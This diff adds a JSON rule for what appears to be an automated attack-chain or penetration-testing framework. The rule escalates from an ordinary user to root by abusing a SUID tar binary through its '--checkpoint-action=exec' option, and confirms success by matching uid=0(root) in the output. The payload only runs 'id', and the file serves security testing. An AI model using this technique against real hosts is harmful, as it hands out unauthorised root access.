@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUID-TAR-001",
+  "name": "SUID tar yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "suid",
+    "gtfobins",
+    "tar"
+  ],
+  "oracle": "stdout contains uid=0(root) after the SUID payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/tar/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.suid",
+        "op": "contains",
+        "value": "/usr/local/bin/tar"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "tar -cf /dev/null /etc/passwd --checkpoint=1 --checkpoint-action=exec=id",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "uid=0\\(root\\)"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
